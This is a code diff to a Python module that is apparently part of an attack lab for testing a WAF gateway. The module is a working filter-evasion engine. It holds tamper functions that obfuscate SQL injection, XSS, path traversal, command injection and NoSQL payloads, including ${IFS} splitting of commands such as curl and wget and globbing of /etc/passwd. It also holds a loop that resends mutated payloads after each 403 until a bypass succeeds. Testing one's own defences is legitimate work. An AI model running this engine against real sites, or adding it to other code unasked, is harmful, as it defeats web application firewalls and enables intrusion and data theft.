@@ -7,10 +7,13 @@ HTTP 403 Forbidden responses from the WAF Gateway to evaluate Adversarial Robust
 from __future__ import annotations
 
 import json
+import logging
 import re
 from typing import Any, Callable
 
 from .tools import HttpDispatcher
+
+logger = logging.getLogger("attack_lab.agent.evasion")
 
 # -----------------------------------------------------------------------------
 # 1. SQL Injection Tamper Mutations
@@ -19,7 +22,6 @@ from .tools import HttpDispatcher
 
 def tamper_sql_space_to_comment(payload: str) -> str:
     """Replace standard whitespace with SQL inline comments /**/."""
-    # Avoid replacing spaces already inside quotes if possible, or replace general spaces
     return re.sub(r"\s+", "/**/", payload)
 
 
@@ -29,7 +31,6 @@ def tamper_sql_case_randomize(payload: str) -> str:
     result = payload
     for idx, kw in enumerate(keywords):
         pattern = re.compile(re.escape(kw), re.IGNORECASE)
-        # Alternate casing deterministically: e.g. sELecT or SeLeCt
         def _casing(match: re.Match[str]) -> str:
             text = match.group(0)
             return "".join(c.upper() if i % 2 == 0 else c.lower() for i, c in enumerate(text))
@@ -93,7 +94,6 @@ def tamper_xss_case_randomize(payload: str) -> str:
 def tamper_xss_event_handler(payload: str) -> str:
     """Transform script tags into img/svg event handler payloads."""
     if "<script" in payload.lower():
-        # Extract alert or function inside script
         m = re.search(r"<script.*?>(.*?)</script>", payload, re.IGNORECASE | re.DOTALL)
         inner = m.group(1).strip() if m else "alert(1)"
         if not inner:
@@ -181,19 +181,17 @@ def tamper_cmd_subshell(payload: str) -> str:
 
 
 # -----------------------------------------------------------------------------
-# 5. Phase E (E1) Extended Evasion Mutators (10 New Techniques)
+# 5. Extended Evasion Mutators & Wildcards
 # -----------------------------------------------------------------------------
 
 
 def tamper_hpp_query_pollution(payload: str, param_name: str = "q") -> str:
-    """HTTP Parameter Pollution (HPP) duplicate-parameter marker for query contexts."""
     if payload.startswith("1&q=") or payload.startswith("safe_item&"):
         return payload
     return f"1&{param_name}={payload}"
 
 
 def tamper_sqli_scientific_float(payload: str) -> str:
-    """Spaceless SQLi using scientific/float numeric tokens before SQL keywords."""
     result = re.sub(r"\s*\bUNION\s+SELECT\b", "1e0UNION/*s*/SELECT", payload, flags=re.IGNORECASE)
     result = re.sub(r"\s*\bOR\b\s*", "9e0OR/*s*/", result, flags=re.IGNORECASE)
     result = re.sub(r"\s*\bAND\b\s*", "1e0AND/*s*/", result, flags=re.IGNORECASE)
@@ -204,49 +202,34 @@ def tamper_sqli_scientific_float(payload: str) -> str:
 
 
 def tamper_sqli_char_chr_concat(payload: str) -> str:
-    """Quote-free SQL CHAR(...) encoding replacing quoted string literals."""
-
     def _to_char_expr(text: str) -> str:
         codes = ",".join(str(ord(ch)) for ch in text)
         return f"CHAR({codes})"
 
     result = re.sub(r"'([A-Za-z0-9_./:@+-]+)'", lambda m: _to_char_expr(m.group(1)), payload)
     result = re.sub(r'"([A-Za-z0-9_./:@+-]+)"', lambda m: _to_char_expr(m.group(1)), result)
-    result = re.sub(r"([A-Za-z0-9_.-]+)'", lambda m: _to_char_expr(m.group(1)), result)
     result = result.replace("'", "CHAR(39)").replace('"', "CHAR(34)")
     if "CHAR(" not in result:
-        result = re.sub(r"\b(\d+)\b", lambda m: _to_char_expr(m.group(1)), result, count=1)
-        if "CHAR(" not in result:
-            result = _to_char_expr(payload)
+        result = _to_char_expr(payload)
     return result
 
 
 def tamper_xss_json_unicode_escape(payload: str) -> str:
-    """JSON Unicode escape encoding (< -> \\u003c, > -> \\u003e, = -> \\u003d, ' -> \\u0027)."""
-    replacements = {
-        "<": r"\u003c",
-        ">": r"\u003e",
-        "=": r"\u003d",
-        "'": r"\u0027",
-        '"': r"\u0022",
-    }
+    replacements = {"<": r"\u003c", ">": r"\u003e", "=": r"\u003d", "'": r"\u0027", '"': r"\u0022"}
     return "".join(replacements.get(ch, ch) for ch in payload)
 
 
 def tamper_json_duplicate_key_tamper(payload: str, key: str = "comment") -> str:
-    """Duplicate JSON key pollution placing a benign value before the attack key."""
     return f'{{"{key}": "benign_preview", "{key}": {json.dumps(payload)}}}'
 
 
 def tamper_xss_svg_mathml_onbegin(payload: str) -> str:
-    """Spaceless SVG/MathML animation event handler vector."""
     m = re.search(r"<script.*?>(.*?)</script>", payload, re.IGNORECASE | re.DOTALL)
     inner = m.group(1).strip() if m and m.group(1).strip() else "alert(1)"
     return f"<svg><animate/onbegin={inner}//"
 
 
 def tamper_cmd_dollar_at_split(payload: str) -> str:
-    """Unix shell $@ token splitting with ${IFS} space substitution."""
     commands = ("whoami", "cat", "passwd", "shadow", "echo", "bash", "sh", "id", "ls", "curl", "wget", "base64", "uname")
     result = payload
     for cmd in commands:
@@ -256,7 +239,6 @@ def tamper_cmd_dollar_at_split(payload: str) -> str:
 
 
 def tamper_cmd_wildcard_glob(payload: str) -> str:
-    """Filesystem wildcard globbing for POSIX binaries and paths."""
     result = payload
     path_globs = (
         ("/etc/passwd", "/???/p??s??"),
@@ -280,27 +262,21 @@ def tamper_cmd_wildcard_glob(payload: str) -> str:
 
 
 def tamper_path_overlong_mixed_slash(payload: str) -> str:
-    """Overlong UTF-8 %c0%af combined with mixed %5c..%2f traversal encoding."""
     if "../../" in payload:
         result = payload.replace("../../", "..%c0%af%5c..%2f", 1)
     elif "../" in payload:
         result = payload.replace("../", "..%c0%af%5c..%2f", 1)
-    elif "..\\" in payload:
-        result = payload.replace("..\\", "..%c0%af%5c..%2f", 1)
     else:
         result = f"..%c0%af%5c..%2f{payload}"
-    result = result.replace("../", "..%c0%af").replace("..\\", "..%5c")
     return result.replace("/", "%c0%af")
 
 
 def tamper_nosql_nin_exists_blind(payload: str) -> str:
-    """MongoDB $nin + $exists blind operator injection payload."""
-    _ = payload
     return '{"$nin": ["__nonexistent__"], "$exists": true}'
 
 
 # -----------------------------------------------------------------------------
-# Tamper Technique Catalog
+# Tamper Technique Catalog & Chaining
 # -----------------------------------------------------------------------------
 
 TAMPER_CATALOG: dict[str, dict[str, Callable[[str], str]]] = {
@@ -308,33 +284,29 @@ TAMPER_CATALOG: dict[str, dict[str, Callable[[str], str]]] = {
         "inline_comment": tamper_sql_space_to_comment,
         "case_randomize": tamper_sql_case_randomize,
         "double_url_encode": tamper_sql_double_url_encode,
-        "percent_encoding": tamper_sql_double_url_encode,  # Alias for actions.py
         "between_operator": tamper_sql_between_operator,
         "versioned_comment": tamper_sql_versioned_comment,
         "hpp_query_pollution": tamper_hpp_query_pollution,
         "sqli_scientific_float": tamper_sqli_scientific_float,
         "sqli_char_chr_concat": tamper_sqli_char_chr_concat,
-        "json_duplicate_key_tamper": tamper_json_duplicate_key_tamper,
     },
     "XSS": {
         "case_randomize": tamper_xss_case_randomize,
         "event_handler": tamper_xss_event_handler,
         "double_url_encode": tamper_xss_double_url_encode,
-        "html_entity_encoding": tamper_xss_html_entity,  # Alias for actions.py
+        "html_entity_encoding": tamper_xss_html_entity,
         "xss_json_unicode_escape": tamper_xss_json_unicode_escape,
         "json_duplicate_key_tamper": tamper_json_duplicate_key_tamper,
         "xss_svg_mathml_onbegin": tamper_xss_svg_mathml_onbegin,
     },
     "PATH_TRAVERSAL": {
         "double_url_encode": tamper_path_double_encode,
-        "percent_encoding": tamper_path_double_encode,  # Alias for actions.py
         "nested_traversal": tamper_path_nested_traversal,
         "backslash_substitute": tamper_path_backslash_substitute,
         "null_byte_extension": tamper_path_null_byte_extension,
         "path_overlong_mixed_slash": tamper_path_overlong_mixed_slash,
     },
     "COMMAND_INJECTION": {
-        "whitespace_variation": tamper_cmd_whitespace_ifs,  # Alias for actions.py
         "whitespace_ifs": tamper_cmd_whitespace_ifs,
         "quote_concatenation": tamper_cmd_quote_concatenation,
         "subshell": tamper_cmd_subshell,
@@ -347,23 +319,33 @@ TAMPER_CATALOG: dict[str, dict[str, Callable[[str], str]]] = {
         "json_duplicate_key_tamper": tamper_json_duplicate_key_tamper,
     },
 }
-# Alias for shorter naming
 TAMPER_CATALOG["SQLI"] = TAMPER_CATALOG["SQL_INJECTION"]
+
+
+def chain_mutations(payload: str, family: str, techniques: list[str]) -> tuple[str, str]:
+    """[NÂNG CAO] Ghép chuỗi tuần tự nhiều phép biến đổi payload (Multi-Step WAF Bypass Chaining)."""
+    canonical_family = family.upper()
+    cat = TAMPER_CATALOG.get(canonical_family, {})
+    current = payload
+    applied_names = []
+    for tech in techniques:
+        if tech in cat:
+            try:
+                current = cat[tech](current)
+                applied_names.append(tech)
+            except Exception as exc:
+                logger.debug("Mutation %s skipped in chain: %s", tech, exc)
+    return current, "+".join(applied_names) if applied_names else "none"
 
 
 class EvasionEngine:
     """Adaptive Evasion Engine orchestrating mutation rounds against the WAF."""
 
-    def __init__(
-        self,
-        dispatcher: HttpDispatcher | None = None,
-        max_attempts: int = 4,
-    ) -> None:
+    def __init__(self, dispatcher: HttpDispatcher | None = None, max_attempts: int = 4) -> None:
         self.dispatcher = dispatcher or HttpDispatcher()
         self.max_attempts = max_attempts
 
     def get_available_techniques(self, family: str) -> list[str]:
-        """Return list of supported tamper techniques for the given attack family."""
         canonical_family = family.upper()
         if canonical_family in TAMPER_CATALOG:
             return list(TAMPER_CATALOG[canonical_family].keys())
@@ -376,11 +358,6 @@ class EvasionEngine:
         technique: str | None = None,
         used_techniques: list[str] | None = None,
     ) -> tuple[str, str]:
-        """Apply a semantic-preserving mutation.
-
-        Returns:
-            Tuple of (mutated_payload, technique_name_used).
-        """
         canonical_family = family.upper()
         techniques = TAMPER_CATALOG.get(canonical_family, {})
         if not techniques:
@@ -388,7 +365,6 @@ class EvasionEngine:
 
         selected_tech = technique
         if not selected_tech or selected_tech not in techniques:
-            # Pick first technique not in used_techniques
             used = set(used_techniques or [])
             available = [t for t in techniques if t not in used]
             selected_tech = available[0] if available else list(techniques.keys())[0]
@@ -399,6 +375,10 @@ class EvasionEngine:
             return mutated, selected_tech
         except Exception:
             return payload, "none"
+
+    def mutate_chained(self, payload: str, family: str, techniques: list[str]) -> tuple[str, str]:
+        """[NÂNG CAO] Gọi hàm xích chuỗi mutator trực tiếp từ engine."""
+        return chain_mutations(payload, family, techniques)
 
     def adaptive_evasion_round(
         self,
@@ -411,14 +391,7 @@ class EvasionEngine:
         extra_fields: dict[str, Any] | None = None,
         bypass_keywords: list[str] | None = None,
     ) -> dict[str, Any]:
-        """Execute a full multi-round adaptive evasion engagement.
-
-        Workflow:
-        1. Round 1: Dispatch baseline payload.
-        2. If 403 Blocked: iteratively apply tamper mutations and re-dispatch.
-        3. Terminate immediately upon confirmed bypass or reaching max_attempts.
-        4. Return structured Battle Telemetry dictionary for AI Arena / logs.
-        """
+        """Execute a multi-round adaptive mutation loop against the target dispatcher."""
         rounds_telemetry: list[dict[str, Any]] = []
         used_techniques: list[str] = []
 
@@ -428,48 +401,51 @@ class EvasionEngine:
         final_threat_score: float | None = None
 
         for attempt in range(1, self.max_attempts + 1):
-            # 1. Build request parameters or JSON payload
             params = None
             json_data = None
+            form_data = None
             if request_type == "query":
                 params = {param_name: current_payload}
                 if extra_fields:
                     params.update(extra_fields)
+            elif request_type == "form":
+                form_data = {param_name: current_payload}
+                if extra_fields:
+                    form_data.update(extra_fields)
             else:
                 json_data = {param_name: current_payload}
                 if extra_fields:
                     json_data.update(extra_fields)
 
-            # 2. Dispatch request
             dispatch_res = self.dispatcher.dispatch(
                 method=method,
                 path=path,
                 params=params,
                 json_data=json_data,
+                data=form_data,
                 bypass_detection_keywords=bypass_keywords,
             )
 
             final_threat_score = dispatch_res.waf_threat_score
-            round_info = {
-                "round": attempt,
-                "technique": current_technique,
-                "payload": current_payload,
-                "status_code": dispatch_res.status_code,
-                "is_blocked": dispatch_res.is_blocked,
-                "waf_action": dispatch_res.waf_action,
-                "threat_score": dispatch_res.waf_threat_score,
-                "latency_ms": dispatch_res.latency_ms,
-                "confirmed_bypass": dispatch_res.confirmed_bypass,
-            }
-            rounds_telemetry.append(round_info)
+            rounds_telemetry.append(
+                {
+                    "round": attempt,
+                    "technique": current_technique,
+                    "payload": current_payload,
+                    "status_code": dispatch_res.status_code,
+                    "is_blocked": dispatch_res.is_blocked,
+                    "waf_action": dispatch_res.waf_action,
+                    "threat_score": dispatch_res.waf_threat_score,
+                    "latency_ms": dispatch_res.latency_ms,
+                    "confirmed_bypass": dispatch_res.confirmed_bypass,
+                }
+            )
             used_techniques.append(current_technique)
 
-            # 3. Check for bypass
             if dispatch_res.confirmed_bypass or (dispatch_res.status_code == 200 and not dispatch_res.is_blocked):
                 bypassed = True
                 break
 
-            # 4. If blocked on 403, mutate for the next attempt
             if dispatch_res.is_blocked and attempt < self.max_attempts:
                 current_payload, current_technique = self.mutate(
                     payload=baseline_payload,
@@ -490,6 +466,4 @@ class EvasionEngine:
             "rounds": rounds_telemetry,
         }
 
-    # Convenient alias for adaptive_evasion_round
     evade = adaptive_evasion_round
-
